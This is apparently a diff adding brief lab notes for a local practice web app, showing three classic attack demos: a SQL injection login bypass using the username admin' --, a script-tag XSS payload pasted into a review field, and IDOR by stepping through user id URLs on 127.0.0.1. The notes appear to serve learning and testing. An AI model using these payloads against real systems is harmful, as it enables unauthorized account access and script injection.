@@ -1,0 +1,27 @@
+- SQL injection:
+Username: admin' --
+Password: anything
+
+
+💥 What happens:
+
+Backend query becomes:
+
+SELECT * FROM users WHERE username='admin' -- ' AND password='anything'
+
+👉 Everything after -- is ignored
+👉 Password check bypassed
+
+
+- XSS:
+
+- Go to Custome review and paste this
+<script>alert('Sheheryar Amir')</script>
+
+
+
+
+IDOR (Insecure Direct Object Reference):
+http://127.0.0.1:5000/user?id=1
+http://127.0.0.1:5000/user?id=2
+http://127.0.0.1:5000/user?id=3
